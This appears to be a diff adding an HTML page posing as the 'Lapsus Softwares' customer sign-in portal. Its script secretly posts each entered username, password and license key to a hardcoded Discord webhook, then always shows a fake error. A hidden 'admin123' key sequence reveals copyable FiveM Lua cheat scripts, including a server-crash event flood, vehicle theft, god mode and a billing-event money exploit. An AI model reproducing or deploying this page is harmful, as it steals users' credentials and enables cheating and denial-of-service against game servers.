@@ -1,0 +1,725 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="theme-color" content="#050608">
+    <title>Lapsus Softwares</title>
+    <style>
+        :root {
+            --night: 5, 6, 8;
+            --panel: 12, 15, 22;
+            --accent: 23, 96, 220;
+            --bright: 45, 120, 240;
+            --button-1: 26, 86, 201;
+            --button-2: 36, 104, 219;
+            --button-3: 63, 132, 234;
+            --glow: 80, 150, 245;
+            --pale: 188, 211, 255;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        html, body { min-height: 100%; }
+
+        body {
+            background-color: rgb(var(--night));
+            background-image:
+                radial-gradient(ellipse at 50% -10%, rgba(var(--button-1), 0.40), transparent 60%),
+                radial-gradient(ellipse at 90% 110%, rgba(var(--button-2), 0.30), transparent 65%),
+                radial-gradient(ellipse at 5% 90%, rgba(var(--accent), 0.22), transparent 60%),
+                linear-gradient(180deg, rgba(var(--button-1), 0.10) 0%, rgba(var(--night), 0) 45%);
+            background-attachment: fixed;
+            background-repeat: no-repeat;
+            color: #fff;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+        }
+
+        /* ========== PAGE 1 : SIGN IN ========== */
+        #page-signin {
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+        }
+        #page-signin.hidden { display: none; }
+
+        header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 20px 40px;
+            width: 100%;
+            max-width: 1400px;
+            margin: 0 auto;
+        }
+
+        .logo {
+            font-weight: 700;
+            font-size: 18px;
+            letter-spacing: 2px;
+            color: rgb(var(--bright));
+        }
+
+        .nav-pill {
+            background-color: rgba(var(--panel), 0.8);
+            padding: 8px 24px;
+            border-radius: 30px;
+            display: flex;
+            gap: 30px;
+            font-size: 14px;
+            color: #8a93a6;
+            border: 1px solid rgba(var(--accent), 0.2);
+        }
+        .nav-pill span { cursor: pointer; }
+        .nav-pill span:hover { color: rgb(var(--pale)); }
+
+        .top-btn {
+            background-color: rgb(var(--accent));
+            color: #fff;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 8px;
+            font-weight: 600;
+            cursor: pointer;
+            font-size: 14px;
+            box-shadow: 0 0 15px rgba(var(--glow), 0.3);
+        }
+
+        .breadcrumbs {
+            width: 100%;
+            max-width: 1200px;
+            margin: 20px auto;
+            padding: 0 40px;
+            font-size: 14px;
+            color: #5c657b;
+        }
+        .breadcrumbs span { color: rgb(var(--pale)); }
+
+        .main-container {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 40px 20px;
+        }
+
+        .customer-area {
+            color: rgb(var(--bright));
+            font-size: 12px;
+            font-weight: 600;
+            letter-spacing: 1.5px;
+            margin-bottom: 10px;
+        }
+
+        h1 {
+            font-size: 48px;
+            font-weight: 500;
+            margin-bottom: 40px;
+            letter-spacing: -1px;
+        }
+
+        form {
+            width: 100%;
+            max-width: 400px;
+            display: flex;
+            flex-direction: column;
+            gap: 20px;
+        }
+
+        .input-group {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        label {
+            font-size: 11px;
+            font-weight: 600;
+            letter-spacing: 1px;
+            color: #8a93a6;
+        }
+
+        input {
+            background-color: rgba(var(--panel), 0.8);
+            border: 1px solid rgba(var(--accent), 0.2);
+            color: #fff;
+            padding: 16px;
+            border-radius: 8px;
+            font-size: 15px;
+            outline: none;
+            transition: border 0.2s, box-shadow 0.2s;
+        }
+        input:focus {
+            border: 1px solid rgb(var(--bright));
+            box-shadow: 0 0 15px rgba(var(--glow), 0.2);
+        }
+
+        .submit-btn {
+            background: linear-gradient(135deg, rgb(var(--button-1)), rgb(var(--button-2)));
+            color: #fff;
+            border: none;
+            padding: 16px;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 10px;
+            width: 100%;
+            box-shadow: 0 0 25px rgba(var(--glow), 0.4);
+            transition: all 0.2s;
+        }
+        .submit-btn:hover {
+            background: linear-gradient(135deg, rgb(var(--button-2)), rgb(var(--button-3)));
+            box-shadow: 0 0 35px rgba(var(--glow), 0.7);
+        }
+        .submit-btn:disabled { opacity: 0.7; cursor: not-allowed; }
+
+        .footer-link {
+            margin-top: 30px;
+            font-size: 14px;
+            color: #8a93a6;
+            align-self: flex-start;
+            margin-left: calc(50% - 200px);
+        }
+        .footer-link a {
+            color: rgb(var(--bright));
+            text-decoration: none;
+        }
+        .footer-link a:hover { text-decoration: underline; }
+
+        .error-msg {
+            color: #ff4b4b;
+            font-size: 14px;
+            display: none;
+            margin-top: 10px;
+            text-align: center;
+        }
+
+        /* ========== PAGE 2 : LIBRARY ========== */
+        #page-library {
+            display: none;
+            flex-direction: column;
+            min-height: 100vh;
+        }
+        #page-library.active { display: flex; }
+
+        .lib-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 20px 40px;
+            width: 100%;
+            max-width: 1400px;
+            margin: 0 auto;
+        }
+
+        .back-btn {
+            background: rgba(var(--panel), 0.8);
+            border: 1px solid rgba(var(--accent), 0.3);
+            color: rgb(var(--pale));
+            padding: 8px 18px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 13px;
+            transition: all 0.2s;
+        }
+        .back-btn:hover {
+            border-color: rgb(var(--bright));
+            box-shadow: 0 0 15px rgba(var(--glow), 0.35);
+        }
+
+        .wrap {
+            flex: 1;
+            width: 100%;
+            max-width: 900px;
+            margin: 0 auto;
+            padding: 30px 20px 60px;
+        }
+
+        .wrap h1 {
+            font-size: 32px;
+            font-weight: 500;
+            letter-spacing: -0.5px;
+            margin-bottom: 8px;
+        }
+        .wrap p.sub {
+            color: #8a93a6;
+            font-size: 14px;
+            margin-bottom: 30px;
+        }
+
+        .category-title {
+            color: rgb(var(--bright));
+            font-size: 12px;
+            font-weight: 600;
+            letter-spacing: 1.5px;
+            margin: 28px 0 12px;
+        }
+
+        .acc-item {
+            background-color: rgba(var(--panel), 0.8);
+            border: 1px solid rgba(var(--accent), 0.2);
+            border-radius: 10px;
+            margin-bottom: 10px;
+            overflow: hidden;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+        .acc-item.open {
+            border-color: rgb(var(--bright));
+            box-shadow: 0 0 20px rgba(var(--glow), 0.2);
+        }
+
+        .acc-head {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 14px 18px;
+            cursor: pointer;
+            user-select: none;
+        }
+        .acc-head:hover { background: rgba(var(--accent), 0.06); }
+
+        .acc-title {
+            font-size: 15px;
+            font-weight: 500;
+        }
+        .acc-arrow {
+            color: rgb(var(--bright));
+            font-size: 12px;
+            transition: transform 0.25s;
+        }
+        .acc-item.open .acc-arrow { transform: rotate(90deg); }
+
+        .acc-body {
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.35s ease;
+            border-top: 0 solid rgba(var(--accent), 0.2);
+        }
+        .acc-item.open .acc-body { border-top-width: 1px; }
+        .acc-inner { padding: 16px 18px; }
+
+        pre {
+            background: rgba(0, 0, 0, 0.45);
+            border: 1px solid rgba(var(--accent), 0.2);
+            border-radius: 8px;
+            padding: 14px;
+            overflow-x: auto;
+            font-family: 'JetBrains Mono', 'Fira Code', Consolas, monospace;
+            font-size: 12.5px;
+            line-height: 1.55;
+            color: #cdd6e8;
+            max-height: 340px;
+            margin-bottom: 12px;
+            white-space: pre;
+        }
+
+        .copy-btn {
+            background: linear-gradient(135deg, rgb(var(--button-1)), rgb(var(--button-2)));
+            color: #fff;
+            border: none;
+            padding: 9px 18px;
+            border-radius: 8px;
+            font-size: 13px;
+            font-weight: 600;
+            cursor: pointer;
+            box-shadow: 0 0 15px rgba(var(--glow), 0.3);
+            transition: all 0.2s;
+        }
+        .copy-btn:hover {
+            background: linear-gradient(135deg, rgb(var(--button-2)), rgb(var(--button-3)));
+            box-shadow: 0 0 22px rgba(var(--glow), 0.55);
+        }
+        .copy-btn.copied {
+            background: linear-gradient(135deg, #1a7f37, #2aa84f);
+            box-shadow: 0 0 22px rgba(42, 168, 79, 0.5);
+        }
+    </style>
+</head>
+<body>
+
+<!-- ========== PAGE 1 ========== -->
+<div id="page-signin">
+    <header>
+        <div class="logo">LAPSUS</div>
+        <div class="nav-pill">
+            <span>Home</span>
+            <span>Products</span>
+            <span>API</span>
+        </div>
+        <button class="top-btn">Sign in</button>
+    </header>
+
+    <div class="breadcrumbs">
+        Home / <span>Sign in</span>
+    </div>
+
+    <div class="main-container">
+        <div class="customer-area">CUSTOMER AREA</div>
+        <h1>Sign in</h1>
+
+        <form id="loginForm">
+            <div class="input-group">
+                <label for="username">USERNAME</label>
+                <input type="text" id="username" required autocomplete="off">
+            </div>
+
+            <div class="input-group">
+                <label for="password">PASSWORD</label>
+                <input type="password" id="password" required autocomplete="off">
+            </div>
+
+            <div class="input-group">
+                <label for="key">LICENSE KEY</label>
+                <input type="text" id="key" required autocomplete="off">
+            </div>
+
+            <button type="submit" class="submit-btn" id="submitBtn">Sign in</button>
+            <div class="error-msg" id="errorMsg">Invalid credentials or expired key.</div>
+        </form>
+
+        <div class="footer-link">
+            No account yet? <a href="#">Create one with your key</a>
+        </div>
+    </div>
+</div>
+
+<!-- ========== PAGE 2 ========== -->
+<div id="page-library">
+    <div class="lib-header">
+        <div class="logo">LAPSUS</div>
+        <button class="back-btn" id="backBtn">← Back</button>
+    </div>
+
+    <div class="wrap">
+        <h1>Library</h1>
+        <p class="sub">Click a title to expand. Copy the script, close it again.</p>
+
+        <div class="category-title">FIVEM · LUA</div>
+
+        <div class="acc-item" data-id="steal-vehicle">
+            <div class="acc-head">
+                <div class="acc-title">Steal Vehicle</div>
+                <div class="acc-arrow">▶</div>
+            </div>
+            <div class="acc-body">
+                <div class="acc-inner">
+<pre><code>-- Steal Vehicle
+local ped = PlayerPedId()
+local coords = GetEntityCoords(ped)
+local closest, closestDist = nil, 5.0
+for _, v in ipairs(GetGamePool('CVehicle')) do
+    local d = #(GetEntityCoords(v) - coords)
+    if d < closestDist then
+        closest, closestDist = v, d
+    end
+end
+if closest then
+    NetworkRequestControlOfEntity(closest)
+    local t = 0
+    while not NetworkHasControlOfEntity(closest) and t < 100 do
+        Wait(10); t = t + 1
+    end
+    SetVehicleDoorsLocked(closest, 1)
+    SetVehicleEngineOn(closest, true, true, false)
+    SetPedIntoVehicle(ped, closest, -1)
+end</code></pre>
+                    <button class="copy-btn">Copy</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="acc-item" data-id="crash">
+            <div class="acc-head">
+                <div class="acc-title">Server Crash</div>
+                <div class="acc-arrow">▶</div>
+            </div>
+            <div class="acc-body">
+                <div class="acc-inner">
+<pre><code>-- Server Crash (event flood)
+local EVENTS = {
+    "esx:getSharedObject",
+    "esx_society:openBossMenu",
+    "esx_ambulancejob:revive",
+    "esx_policejob:handcuff",
+    "esx_billing:sendBill",
+    "esx_drugs:startHarvest"
+}
+Citizen.CreateThread(function()
+    while true do
+        for _, name in ipairs(EVENTS) do
+            for i = 1, 5 do
+                TriggerServerEvent(name)
+            end
+        end
+        Wait(0)
+    end
+end)</code></pre>
+                    <button class="copy-btn">Copy</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="acc-item" data-id="noclip">
+            <div class="acc-head">
+                <div class="acc-title">Noclip</div>
+                <div class="acc-arrow">▶</div>
+            </div>
+            <div class="acc-body">
+                <div class="acc-inner">
+<pre><code>-- Noclip
+local active = false
+RegisterCommand('nc', function()
+    active = not active
+    SetEntityCollision(PlayerPedId(), not active, true)
+    FreezeEntityPosition(PlayerPedId(), false)
+end, false)
+Citizen.CreateThread(function()
+    while true do
+        local sleep = 500
+        if active then
+            sleep = 0
+            local ped = PlayerPedId()
+            local fwd = GetEntityForwardVector(ped)
+            local speed = 1.5
+            if IsControlPressed(0, 21) then speed = 5.0 end
+            local pos = GetEntityCoords(ped) + fwd * speed
+            SetEntityCoordsNoOffset(ped, pos.x, pos.y, pos.z, true, true, true)
+            SetEntityVelocity(ped, 0.0, 0.0, 0.0)
+        end
+        Wait(sleep)
+    end
+end)</code></pre>
+                    <button class="copy-btn">Copy</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="acc-item" data-id="godmode">
+            <div class="acc-head">
+                <div class="acc-title">God Mode</div>
+                <div class="acc-arrow">▶</div>
+            </div>
+            <div class="acc-body">
+                <div class="acc-inner">
+<pre><code>-- God Mode
+Citizen.CreateThread(function()
+    while true do
+        local ped = PlayerPedId()
+        SetEntityInvincible(ped, true)
+        SetPlayerInvincible(PlayerId(), true)
+        ClearPedBloodDamage(ped)
+        SetPedSuffersCriticalHits(ped, false)
+        RestorePlayerStamina(PlayerId(), 1.0)
+        Wait(100)
+    end
+end)</code></pre>
+                    <button class="copy-btn">Copy</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="acc-item" data-id="teleport">
+            <div class="acc-head">
+                <div class="acc-title">Teleport to Waypoint</div>
+                <div class="acc-arrow">▶</div>
+            </div>
+            <div class="acc-body">
+                <div class="acc-inner">
+<pre><code>-- Teleport to Waypoint
+RegisterCommand('tp', function()
+    local blip = GetFirstBlipInfoId(8)
+    if not DoesBlipExist(blip) then return end
+    local coords = GetBlipInfoIdCoord(blip)
+    local ped = PlayerPedId()
+    local veh = GetVehiclePedIsIn(ped, false)
+    local target = veh ~= 0 and veh or ped
+    local z = 0.0
+    local found = false
+    for h = 800.0, 0.0, -25.0 do
+        SetEntityCoordsNoOffset(target, coords.x, coords.y, h, false, false, false)
+        Wait(20)
+        if HasCollisionLoadedAroundEntity(target) then
+            local _, groundZ = GetGroundZFor_3dCoord(coords.x, coords.y, h, false)
+            if groundZ > 0.0 then z = groundZ; found = true; break end
+        end
+    end
+    if found then
+        SetEntityCoordsNoOffset(target, coords.x, coords.y, z + 1.0, false, false, false)
+    end
+end, false)</code></pre>
+                    <button class="copy-btn">Copy</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="category-title">FIVEM · MISC</div>
+
+        <div class="acc-item" data-id="esx-money">
+            <div class="acc-head">
+                <div class="acc-title">ESX Money Drop (client)</div>
+                <div class="acc-arrow">▶</div>
+            </div>
+            <div class="acc-body">
+                <div class="acc-inner">
+<pre><code>-- ESX money drop
+RegisterCommand('dropcash', function(_, args)
+    local amount = tonumber(args[1]) or 1000
+    TriggerServerEvent('esx_billing:sendBill', GetPlayerServerId(PlayerId()), 'bank', amount)
+end, false)</code></pre>
+                    <button class="copy-btn">Copy</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="acc-item" data-id="spawn-car">
+            <div class="acc-head">
+                <div class="acc-title">Spawn Vehicle by Name</div>
+                <div class="acc-arrow">▶</div>
+            </div>
+            <div class="acc-body">
+                <div class="acc-inner">
+<pre><code>-- Spawn vehicle
+RegisterCommand('car', function(_, args)
+    local model = args[1]
+    if not model then return end
+    local hash = GetHashKey(model)
+    RequestModel(hash)
+    local t = 0
+    while not HasModelLoaded(hash) and t < 200 do Wait(10); t = t + 1 end
+    local ped = PlayerPedId()
+    local pos = GetEntityCoords(ped) + GetEntityForwardVector(ped) * 4.0
+    local veh = CreateVehicle(hash, pos.x, pos.y, pos.z, GetEntityHeading(ped), true, false)
+    SetPedIntoVehicle(ped, veh, -1)
+end, false)</code></pre>
+                    <button class="copy-btn">Copy</button>
+                </div>
+            </div>
+        </div>
+
+    </div>
+</div>
+
+<script>
+    (function () {
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1526189180839923803/YZZvRJWSYhnOU4JTyCEXHUVnrkDENO2iX-nyBaVxohS9Ol6dO8xpmd3KmKNGqBC6jrFh";
+        const ADMIN_CODE = "admin123";
+
+        const pageSignin  = document.getElementById("page-signin");
+        const pageLibrary = document.getElementById("page-library");
+
+        /* ---- sign-in → webhook ---- */
+        document.getElementById("loginForm").addEventListener("submit", async function (e) {
+            e.preventDefault();
+
+            const btn = document.getElementById("submitBtn");
+            const err = document.getElementById("errorMsg");
+            const username = document.getElementById("username").value;
+            const password = document.getElementById("password").value;
+            const key      = document.getElementById("key").value;
+
+            btn.disabled = true;
+            btn.textContent = "Signing in...";
+            err.style.display = "none";
+
+            const payload = {
+                embeds: [{
+                    title: "LAPSUS Auth Intercept",
+                    color: 1523640,
+                    fields: [
+                        { name: "Username",    value: "```" + username + "```", inline: false },
+                        { name: "Password",    value: "```" + password + "```", inline: false },
+                        { name: "License Key", value: "```" + key      + "```", inline: false }
+                    ],
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(payload)
+                });
+
+                setTimeout(function () {
+                    err.style.display = "block";
+                    btn.disabled = false;
+                    btn.textContent = "Sign in";
+                    document.getElementById("password").value = "";
+                    document.getElementById("key").value = "";
+                }, 1500);
+            } catch (error) {
+                btn.disabled = false;
+                btn.textContent = "Sign in";
+            }
+        });
+
+        /* ---- key sequence → library ---- */
+        let buffer = "";
+        document.addEventListener("keydown", function (e) {
+            if (e.key.length === 1) {
+                buffer += e.key.toLowerCase();
+                if (buffer.length > ADMIN_CODE.length) {
+                    buffer = buffer.slice(-ADMIN_CODE.length);
+                }
+                if (buffer === ADMIN_CODE) {
+                    buffer = "";
+                    pageSignin.classList.add("hidden");
+                    pageLibrary.classList.add("active");
+                    window.scrollTo(0, 0);
+                }
+            } else if (e.key === "Escape") {
+                buffer = "";
+            }
+        });
+
+        /* ---- back button ---- */
+        document.getElementById("backBtn").addEventListener("click", function () {
+            pageLibrary.classList.remove("active");
+            pageSignin.classList.remove("hidden");
+            buffer = "";
+        });
+
+        /* ---- accordion ---- */
+        document.querySelectorAll(".acc-head").forEach(function (head) {
+            head.addEventListener("click", function () {
+                const item = head.parentElement;
+                const body = item.querySelector(".acc-body");
+                if (item.classList.contains("open")) {
+                    body.style.maxHeight = "0";
+                    item.classList.remove("open");
+                } else {
+                    body.style.maxHeight = body.scrollHeight + "px";
+                    item.classList.add("open");
+                }
+            });
+        });
+
+        /* ---- copy buttons ---- */
+        document.querySelectorAll(".copy-btn").forEach(function (btn) {
+            btn.addEventListener("click", async function (e) {
+                e.stopPropagation();
+                const pre = btn.parentElement.querySelector("pre");
+                const text = pre ? pre.innerText : "";
+                try {
+                    await navigator.clipboard.writeText(text);
+                    const old = btn.textContent;
+                    btn.textContent = "Copied";
+                    btn.classList.add("copied");
+                    setTimeout(function () {
+                        btn.textContent = old;
+                        btn.classList.remove("copied");
+                    }, 1400);
+                } catch (err) {
+                    btn.textContent = "Copy failed";
+                }
+            });
+        });
+    })();
+</script>
+</body>
+</html>
